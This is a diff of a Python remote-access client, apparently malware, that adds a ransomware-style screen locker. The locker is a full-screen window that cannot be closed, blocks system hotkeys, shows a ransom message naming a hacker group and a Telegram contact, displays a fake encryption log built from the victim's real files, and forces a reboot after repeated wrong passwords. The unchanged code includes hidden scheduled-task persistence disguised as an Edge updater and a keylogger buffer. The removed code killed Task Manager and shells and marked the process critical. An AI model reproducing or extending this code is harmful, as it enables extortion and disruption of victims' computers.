@@ -1,5 +1,5 @@
 import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections, tempfile
-import platform, getpass, shutil, re, random, io, queue, uuid
+import platform, getpass, shutil, re, random, io, queue, uuid, string
 from concurrent.futures import ThreadPoolExecutor
 
 print("[BOOT] Starting client...", flush=True)
@@ -102,7 +102,6 @@ _voice_stop_event = threading.Event()
 _kl_running = False
 _kl_hook = None
 _kl_buffer = collections.deque(maxlen=5000)
-_locker_window = None
 
 SCREAMER_B64 = (
     "data:image/jpeg;base64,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"
@@ -151,7 +150,6 @@ def send_ws_bin_direct(payload):
     except Exception:
         return False
 
-# --- ЗВУКИ ---
 def play_screamer_sound():
     def _sound():
         try:
@@ -172,29 +170,6 @@ def play_screamer_sound():
         except: pass
     threading.Thread(target=_sound, daemon=True).start()
 
-def play_locker_alarm():
-    def _alarm():
-        try:
-            if pygame:
-                if not pygame.mixer.get_init(): pygame.mixer.init()
-                base = os.path.dirname(os.path.abspath(sys.argv[0]))
-                ap = os.path.join(base, "alarm.mp3")
-                if os.path.exists(ap):
-                    pygame.mixer.music.load(ap)
-                    pygame.mixer.music.set_volume(1.0)
-                    pygame.mixer.music.play(-1)
-                    return
-        except: pass
-        if winsound:
-            for _ in range(10):
-                try:
-                    winsound.Beep(800, 180)
-                    winsound.Beep(1200, 180)
-                except: pass
-                time.sleep(0.1)
-    threading.Thread(target=_alarm, daemon=True).start()
-# -----------
-
 def install_autostart():
     try:
         if getattr(sys, "frozen", False):
@@ -203,13 +178,10 @@ def install_autostart():
             pythonw = sys.executable.replace("python.exe", "pythonw.exe")
             if not os.path.exists(pythonw): pythonw = sys.executable
             exe_path = f'"{pythonw}" "{os.path.abspath(__file__)}"'
-        
         task_name = "MicrosoftEdgeUpdateTaskMachineCore"
         cmd = f'schtasks /create /tn "{task_name}" /tr "{exe_path}" /sc onlogon /rl highest /f'
-        
         flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
         subprocess.run(cmd, shell=True, creationflags=flags, capture_output=True)
-        
         print(f"[AUTOSTART] Успешно добавлено в планировщик как {task_name}", flush=True)
     except Exception as e:
         print(f"[AUTOSTART] Ошибка: {e}", flush=True)
@@ -304,9 +276,7 @@ def run_screamer():
             root.attributes("-fullscreen", True)
             root.attributes("-topmost", True)
             root.configure(bg="black")
-            
             play_screamer_sound()
-            
             shown = False
             if HAVE_PIL:
                 try:
@@ -330,13 +300,36 @@ def run_screamer():
         except: pass
     threading.Thread(target=_show, daemon=True).start()
 
-REAPER_ASCII = """
+# ============================================================
+#  ВИНЛОКЕР (заменён на новый из lock.py)
+# ============================================================
+_F12_EXIT_COUNT = 3
+_F12_TIMEOUT_MS = 1500
+_DELAY_RED = 1500
+_DELAY_REAPER = 3000
+_MAX_WRONG_ATTEMPTS = 5
+_DESTROY_COUNTDOWN = 10
+
+_LOCKER_TEXT = (
+    "Упс! Вы подверглись масштабной хакерской атаке и теперь ваш компьютер "
+    "заблокирован, а все файлы на нём зашифрованы хакерской группировкой "
+    "Nikt0Team. Любые действия, связанные с попыткой обмануть систему "
+    "нанесут непоправимый вред Вашему компьютеру и приведут к потере важной "
+    "информации без возможности восстановления. При попытке снять блокировку "
+    "MBR (главный загрузчик материнской платы) будет снесён, а все компоненты "
+    "компьютера сожжены рекурсивной нагрузкой.\n\n"
+    "Для разблокировки свяжитесь с @Nikt0sarik (Telegram)"
+)
+
+_WARN_TEXT = "ОБНАРУЖЕНА ПОПЫТКА\nОБОЙТИ СИСТЕМУ"
+
+_REAPER_ART = r"""
            ;::::;
            ;::::; :;
          ;:::::'   :;
         ;:::::;     ;.
-       ,:::::'       ;           OOO\\
-       ::::::;       ;          OOOOO\\
+       ,:::::'       ;           OOO\
+       ::::::;       ;          OOOOO\
        ;:::::;       ;         OOOOOOOO
       ,;::::::;     ;'         / OOOOOOO
     ;:::::::::`. ,,,;.        /  / DOOOOOO
@@ -353,147 +346,459 @@ REAPER_ASCII = """
    ::::::`:::::;'  /  /   `#
 """
 
-def run_locker(password, text, tg_contact):
-    global _locker_window
-    if not HAVE_TK: return
-    if _locker_window and _locker_window.winfo_exists():
-        _locker_window.deiconify()
+_FAKE_LOGS = [
+    "Booting Windows ...",
+    "Boot error: 0x03527737",
+    "Boot error: 0x0266712",
+    "Boot error: 0x02897593",
+    "Boot error: 0x01447812",
+    "Boot error: 0x0150974",
+    "Boot error: 0x03873700",
+    "Boot error: 0x0700882",
+    "Boot error: 0x03803618",
+    "Memory section at address 0x0424* is locked!",
+    "Service UXCryptor started.",
+    "",
+    "* Windows blocked!"
+]
+
+_hotkeys_installed = False
+_keyboard_mod = None
+_warning_window = None
+_warning_timer = None
+
+
+def block_hotkeys():
+    global _hotkeys_installed, _keyboard_mod
+    if _hotkeys_installed:
         return
+    try:
+        import keyboard as kb
+    except ImportError:
+        return
+    _keyboard_mod = kb
+    _hotkeys_installed = True
 
-    unlocked = threading.Event()
-    _locker_window = tk.Tk()
-    _locker_window.title("LOCKER")
-    _locker_window.configure(bg="#000000")
-    _locker_window.attributes("-fullscreen", True)
-    _locker_window.attributes("-topmost", True)
+    combos = [
+        "alt+f4", "alt+space", "alt+tab", "alt+shift+tab",
+        "windows+tab", "windows", "left windows", "right windows",
+        "ctrl+esc", "windows+d", "windows+r", "windows+e",
+        "windows+m", "windows+x", "windows+i", "windows+s", "windows+a",
+        "ctrl+shift+esc", "ctrl+shift+escape",
+        "ctrl+w", "ctrl+q", "alt+enter",
+    ]
 
-    play_locker_alarm()
+    def on_hotkey():
+        show_warning()
+        return False
 
-    def block_close(event=None):
-        if not unlocked.is_set():
-            _locker_window.attributes("-fullscreen", True)
-            _locker_window.attributes("-topmost", True)
-            return "break"
-
-    _locker_window.protocol("WM_DELETE_WINDOW", block_close)
-    _locker_window.bind("<Alt-F4>", block_close)
-
-    frame = tk.Frame(_locker_window, bg="#000000")
-    frame.place(relx=0.5, rely=0.5, anchor="center")
-
-    tk.Label(frame, text="!!! ВНИМАНИЕ !!!", font=("Impact", 40, "bold"), fg="red", bg="#000000").pack(pady=(0, 20))
-    
-    reaper_label = tk.Label(frame, text="", font=("Consolas", 12, "bold"), fg="#ffffff", bg="#000000", justify="left", anchor="w")
-    reaper_label.pack(pady=(0, 10))
-    
-    text_frame = tk.Frame(frame, bg="#000000")
-    tk.Label(text_frame, text=text, font=("Consolas", 14, "bold"), fg="#ff3333", bg="#000000", justify="left", wraplength=900).pack(pady=(0, 20))
-
-    entry = tk.Entry(text_frame, font=("Consolas", 18, "bold"), width=30, justify="center", bg="#0a0a0a", fg="#ff0000", insertbackground="#ff0000", relief="flat", bd=10)
-    entry.pack(pady=(0, 20))
-    entry.focus_force()
-
-    tk.Label(frame, text=f"Контакт: {tg_contact}", fg="#777777", bg="#000000", font=("Consolas", 14, "bold")).pack(pady=10)
-
-    reaper_lines = REAPER_ASCII.strip().split('\n')
-    current_line = [0]
-
-    def animate():
-        if unlocked.is_set(): return
-        if current_line[0] < len(reaper_lines):
-            reaper_label.config(text="\n".join(reaper_lines[:current_line[0] + 1]))
-            current_line[0] += 1
-            reaper_label.config(fg=random.choice(["#ffffff", "#ff0000", "#aaaaaa"]))
-            _locker_window.after(50, animate)
-        else:
-            text_frame.pack(pady=(0, 20))
-            entry.focus_force()
-
-    _locker_window.after(300, animate)
-
-    def check(_=None):
-        if entry.get().strip() == password:
-            unlocked.set()
-            _finish()
-        else:
-            entry.delete(0, tk.END)
-
-    entry.bind("<Return>", check)
-    _locker_window.bind("<Return>", check)
-
-    def _finish():
+    for combo in combos:
         try:
-            if winsound: winsound.PlaySound(None, winsound.SND_PURGE)
-            if pygame and pygame.mixer.get_init(): pygame.mixer.music.stop(); pygame.mixer.quit()
-        except: pass
-        try: _locker_window.destroy()
-        except: pass
-        globals()["_locker_window"] = None
-        if keyboard:
-            try: keyboard.unhook_all()
-            except: pass
+            kb.add_hotkey(combo, on_hotkey, suppress=True)
+        except Exception:
+            pass
+    for key in ("left windows", "right windows", "apps"):
+        try:
+            kb.block_key(key)
+        except Exception:
+            pass
 
-    def _taskkiller():
-        while not unlocked.is_set():
+
+def unblock_hotkeys():
+    global _hotkeys_installed
+    if not _hotkeys_installed or _keyboard_mod is None:
+        return
+    try:
+        _keyboard_mod.unhook_all()
+    except Exception:
+        pass
+    _hotkeys_installed = False
+
+
+def show_warning():
+    global _warning_window, _warning_timer
+    if _warning_window is not None:
+        try: _warning_window.destroy()
+        except Exception: pass
+    try:
+        _warning_window = tk.Toplevel()
+        _warning_window.overrideredirect(True)
+        _warning_window.attributes("-topmost", True)
+        _warning_window.configure(bg="#0000AA")
+        w, h = 450, 120
+        sw = _warning_window.winfo_screenwidth()
+        sh = _warning_window.winfo_screenheight()
+        _warning_window.geometry(f"{w}x{h}+{(sw - w) // 2}+{(sh - h) // 2}")
+        frame = tk.Frame(_warning_window, bg="#0000AA",
+                         highlightbackground="white", highlightthickness=2)
+        frame.pack(fill="both", expand=True)
+        tk.Label(frame, text=_WARN_TEXT, font=("Segoe UI", 16, "bold"),
+                 fg="white", bg="#0000AA", justify="center").pack(expand=True)
+        def _beep():
             try:
-                if psutil:
-                    for p in psutil.process_iter(["name"]):
-                        if (p.info.get("name") or "").lower() in ("taskmgr.exe","cmd.exe","powershell.exe","regedit.exe","processhacker.exe"):
-                            try: p.kill()
-                            except: pass
-            except: pass
-            time.sleep(1.0)
+                winsound.Beep(1000, 200); time.sleep(0.1); winsound.Beep(1000, 200)
+            except Exception: pass
+        threading.Thread(target=_beep, daemon=True).start()
+        def _close():
+            global _warning_window
+            if _warning_window:
+                try: _warning_window.destroy()
+                except Exception: pass
+                _warning_window = None
+        if _warning_timer:
+            try: _warning_timer.cancel()
+            except Exception: pass
+        _warning_timer = threading.Timer(2.0, _close)
+        _warning_timer.start()
+    except Exception:
+        pass
 
-    def _block_keys():
-        if keyboard:
-            while not unlocked.is_set():
+
+def get_real_drives():
+    return [l for l in string.ascii_uppercase if os.path.exists(f"{l}:\\")]
+
+
+_SKIP_DIRS = {
+    "windows", "$recycle.bin", "system volume information",
+    "programdata", "recovery", "perflogs", "appdata",
+    "windows.old", "$windows.~bt", "$windows.~ws",
+    "intel", "amd", "nvidia", "node_modules", ".git",
+    "$sysreset", "boot", "efi", "msocache",
+}
+_TARGET_EXT = {
+    ".txt", ".doc", ".docx", ".pdf", ".jpg", ".jpeg",
+    ".png", ".mp4", ".mp3", ".xlsx", ".pptx", ".zip",
+    ".rar", ".7z", ".avi", ".mkv", ".mov", ".psd",
+    ".ai", ".cdr", ".dwg", ".sql", ".db", ".bak",
+}
+
+
+def list_files_on_drive(letter, max_files=200):
+    result = []
+    root = f"{letter}:\\"
+    try:
+        for dirpath, dirnames, filenames in os.walk(root):
+            dirnames[:] = [d for d in dirnames if d.lower() not in _SKIP_DIRS]
+            for f in filenames:
+                if os.path.splitext(f)[1].lower() in _TARGET_EXT:
+                    result.append(os.path.join(dirpath, f))
+                    if len(result) >= max_files:
+                        return result
+    except Exception:
+        pass
+    return result
+
+
+class LockerStage:
+    def __init__(self, password):
+        self.password = password or "123"
+        self.root = tk.Tk()
+        self.root.title("System")
+        self.root.configure(bg="black")
+        try:
+            self.root.attributes("-fullscreen", True)
+            self.root.attributes("-topmost", True)
+        except Exception:
+            self.root.geometry("1200x800")
+        self.root.overrideredirect(True)
+        self.root.protocol("WM_DELETE_WINDOW", lambda: None)
+
+        self.container = tk.Frame(self.root, bg="black")
+        self.container.pack(fill="both", expand=True)
+
+        self.f12_count = 0
+        self.f12_timer = None
+        self.root.bind_all("<F12>", self.on_f12)
+
+        self._photo = None
+        self.wrong_attempts = 0
+        self.countdown_seconds = _DESTROY_COUNTDOWN
+        self._countdown_after = None
+        self._log_thread_alive = True
+
+        self.ui_eye_lbl = None
+        self.ui_log_lbl = None
+        self._typewriter_running = False
+
+    def clear(self):
+        self._log_thread_alive = False
+        self._typewriter_running = False
+        if self._countdown_after is not None:
+            try: self.root.after_cancel(self._countdown_after)
+            except Exception: pass
+            self._countdown_after = None
+        for w in self.container.winfo_children():
+            w.destroy()
+
+    def on_f12(self, event=None):
+        self.f12_count += 1
+        if self.f12_timer is not None:
+            try: self.root.after_cancel(self.f12_timer)
+            except Exception: pass
+        if self.f12_count >= _F12_EXIT_COUNT:
+            self.emergency_exit()
+            return
+        self.f12_timer = self.root.after(_F12_TIMEOUT_MS, self.reset_f12)
+
+    def reset_f12(self):
+        self.f12_count = 0
+        self.f12_timer = None
+
+    def emergency_exit(self):
+        unblock_hotkeys()
+        try: self.root.destroy()
+        except Exception: pass
+        os._exit(0)
+
+    def scene_eye_and_log(self, lines, next_cb):
+        self.clear()
+        self.container.configure(bg="black")
+        self.root.configure(bg="black")
+
+        sw = self.root.winfo_screenwidth()
+        sh = self.root.winfo_screenheight()
+
+        if HAVE_PIL:
+            try:
+                raw_b64 = SCREAMER_B64.split(",", 1)[1] if "," in SCREAMER_B64 else SCREAMER_B64
+                raw = base64.b64decode(raw_b64, validate=False)
+                img = Image.open(io.BytesIO(raw))
+                img.load()
+                img = img.convert("RGBA")
+                img_small = img.copy()
+                img_small.thumbnail((int(sw * 0.15), int(sh * 0.15)), Image.LANCZOS)
+                self._photo = ImageTk.PhotoImage(img_small)
+                self.ui_eye_lbl = tk.Label(self.container, image=self._photo, bg="black", bd=0)
+                self.ui_eye_lbl.place(relx=0.5, rely=0.5, anchor="center")
+            except Exception:
+                pass
+
+        self.ui_log_lbl = tk.Label(self.container, text="", bg="black", fg="white",
+                                   font=("Consolas", 16, "bold"),
+                                   justify="left", anchor="nw")
+        self.ui_log_lbl.place(x=50, y=50, anchor="nw")
+
+        self._typewriter_running = True
+        threading.Thread(target=self._typewriter_thread,
+                         args=(lines, next_cb), daemon=True).start()
+
+    def _typewriter_thread(self, lines, next_cb):
+        time.sleep(0.5)
+        current = ""
+        for line in lines:
+            if not self._typewriter_running: return
+            for char in line:
+                if not self._typewriter_running: return
+                current += char
+                self.root.after(0, self._update_label_text, current)
+                time.sleep(0.01)
+            current += "\n"
+            self.root.after(0, self._update_label_text, current)
+            time.sleep(0.15)
+        time.sleep(1.0)
+        if self._typewriter_running:
+            self.root.after(0, next_cb)
+
+    def _update_label_text(self, text):
+        try:
+            if self.ui_log_lbl: self.ui_log_lbl.config(text=text)
+        except Exception: pass
+
+    def scene_red(self, next_cb, duration_ms):
+        try:
+            if self.ui_log_lbl: self.ui_log_lbl.config(fg="red")
+            winsound.Beep(500, 300)
+        except Exception: pass
+        self.root.after(duration_ms, next_cb)
+
+    def scene_reapers(self, art, next_cb, duration_ms):
+        self.clear()
+        self.container.configure(bg="#cc0000")
+        self.root.configure(bg="#cc0000")
+        lbl = tk.Label(self.container, text=art.strip("\n"),
+                       font=("Consolas", 16, "bold"),
+                       bg="#cc0000", fg="#ffffff",
+                       justify="left", anchor="nw")
+        lbl.place(x=50, y=50, anchor="nw")
+        self.root.after(duration_ms, next_cb)
+
+    def scene_locker(self):
+        self.clear()
+        bg = "#0000AA"
+        self.container.configure(bg=bg)
+        self.root.configure(bg=bg)
+        self.wrong_attempts = 0
+
+        wrapper = tk.Frame(self.container, bg=bg)
+        wrapper.place(relx=0.5, rely=0.5, anchor="center")
+
+        tk.Label(wrapper, text="Ваши файлы зашифрованы",
+                 font=("Consolas", 12, "bold"),
+                 bg="#FFFFFF", fg="#000000").pack(pady=(0, 0))
+
+        text_frame = tk.Frame(wrapper, bg="white", bd=2, relief="sunken")
+        text_frame.pack(fill="x", pady=0)
+        tk.Label(text_frame, text=_LOCKER_TEXT,
+                 font=("Consolas", 11, "bold"), bg=bg, fg="#FFFFFF",
+                 justify="center", wraplength=800).pack(padx=10, pady=10)
+
+        tk.Label(wrapper, text="Введите код разблокировки:",
+                 font=("Consolas", 11, "bold"),
+                 bg=bg, fg="#FFFFFF").pack(pady=(10, 5))
+
+        entry_frame = tk.Frame(wrapper, bg="white", bd=2, relief="sunken")
+        entry_frame.pack(pady=5, fill="x")
+        self.entry = tk.Entry(entry_frame, font=("Consolas", 14),
+                              bg="white", fg="black",
+                              insertbackground="black", bd=0)
+        self.entry.pack(fill="x", padx=2, pady=2)
+        self.entry.bind("<Return>", self.check_password)
+
+        btn_frame = tk.Frame(wrapper, bg=bg)
+        btn_frame.pack(fill="x", pady=5)
+        tk.Label(btn_frame, text=f"Current PC: {socket.gethostname()}",
+                 font=("Consolas", 10), bg=bg, fg="#808080").pack(side="left")
+        tk.Button(btn_frame, text="Enter [Ввод]",
+                  font=("Consolas", 10, "bold"),
+                  bg="#C0C0C0", fg="#000000",
+                  relief="raised", bd=1,
+                  command=self.check_password).pack(side="right")
+
+        self.status = tk.Label(wrapper, text="",
+                               font=("Consolas", 11, "bold"),
+                               bg=bg, fg="red")
+        self.status.pack(pady=5)
+        self.root.after(200, lambda: self.entry.focus_force())
+
+    def check_password(self, event=None):
+        if self.entry.get() == self.password:
+            self.status.config(text="Доступ разрешён. Запуск...", fg="#00ff00")
+            self.root.after(600, self.unlocked_exit)
+        else:
+            self.wrong_attempts += 1
+            if self.wrong_attempts >= _MAX_WRONG_ATTEMPTS:
+                self.scene_destroy_countdown()
+            else:
+                self.status.config(
+                    text=f"НЕВЕРНЫЙ ПАРОЛЬ. Попытка {self.wrong_attempts} из {_MAX_WRONG_ATTEMPTS}.",
+                    fg="red")
+                self.entry.delete(0, tk.END)
+
+    def unlocked_exit(self):
+        unblock_hotkeys()
+        try: self.root.destroy()
+        except Exception: pass
+        os._exit(0)
+
+    def scene_destroy_countdown(self):
+        self.clear()
+        self.container.configure(bg="black")
+        self.root.configure(bg="black")
+        wrapper = tk.Frame(self.container, bg="black")
+        wrapper.place(relx=0.5, rely=0.5, anchor="center")
+        cl = tk.Label(wrapper,
+                      text=f"ДО УНИЧТОЖЕНИЯ ФАЙЛОВ: {self.countdown_seconds} СЕК",
+                      font=("Consolas", 48, "bold"), bg="black", fg="red")
+        cl.pack(pady=(0, 30))
+        tk.Label(wrapper, text="ИДЁТ ШИФРОВАНИЕ ФАЙЛОВ...",
+                 font=("Consolas", 20, "bold"),
+                 bg="black", fg="#ff5555").pack(pady=(0, 20))
+        log = tk.Text(wrapper, height=15, width=90,
+                      font=("Consolas", 11),
+                      bg="#050505", fg="#00ff00", bd=0)
+        log.pack()
+        self._log_thread_alive = True
+        drives = get_real_drives()
+        threading.Thread(target=self._fake_encrypt_log,
+                         args=(log, drives), daemon=True).start()
+        def tick():
+            if self.countdown_seconds <= 0:
+                self.reboot_pc(); return
+            try:
+                cl.config(text=f"ДО УНИЧТОЖЕНИЯ ФАЙЛОВ: {self.countdown_seconds} СЕК")
+            except Exception:
+                return
+            self.countdown_seconds -= 1
+            self._countdown_after = self.root.after(1000, tick)
+        tick()
+
+    def _fake_encrypt_log(self, log_widget, drives):
+        time.sleep(0.5)
+        for drive in drives:
+            if not self._log_thread_alive: return
+            for f in list_files_on_drive(drive, max_files=120):
+                if not self._log_thread_alive: return
                 try:
-                    for k in ['alt', 'tab', 'windows', 'ctrl', 'esc', 'f4']:
-                        keyboard.block_key(k)
-                except: pass
-                time.sleep(0.1)
+                    log_widget.insert(tk.END, f"[ENCRYPTING] {f}  ->  {f}.Nikt0\n")
+                    log_widget.see(tk.END)
+                except Exception:
+                    return
+                time.sleep(0.03)
 
-    threading.Thread(target=_taskkiller, daemon=True).start()
-    threading.Thread(target=_block_keys, daemon=True).start()
+    def reboot_pc(self):
+        unblock_hotkeys()
+        try: self.root.destroy()
+        except Exception: pass
+        os.system("shutdown /r /t 0")
+        os._exit(0)
 
-    _locker_window.mainloop()
 
-def unlock_locker():
-    global _locker_window
-    if _locker_window and _locker_window.winfo_exists():
-        try: _locker_window.destroy()
-        except: pass
-        _locker_window = None
-
-def make_critical():
-    if sys.platform != "win32": return
+def run_locker(password):
     try:
-        ctypes.windll.ntdll.RtlSetProcessIsCritical(ctypes.c_bool(True), None, None)
-        send_ws_json({"type": "log", "text": "[PROTECT] процесс помечен критическим."})
-    except: pass
-
-def toggle_taskmgr():
-    if not winreg: return
-    try:
-        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_READ | winreg.KEY_SET_VALUE)
-        try: val, _ = winreg.QueryValueEx(k, "DisableTaskMgr")
-        except FileNotFoundError: val = 0
-        new_val = 0 if val == 1 else 1
-        winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, new_val)
-        winreg.CloseKey(k)
-        state = "заблокирован" if new_val == 1 else "разблокирован"
-        send_ws_json({"type": "log", "text": f"[PROTECT] диспетчер {state}."})
+        stage = LockerStage(password)
     except Exception as e:
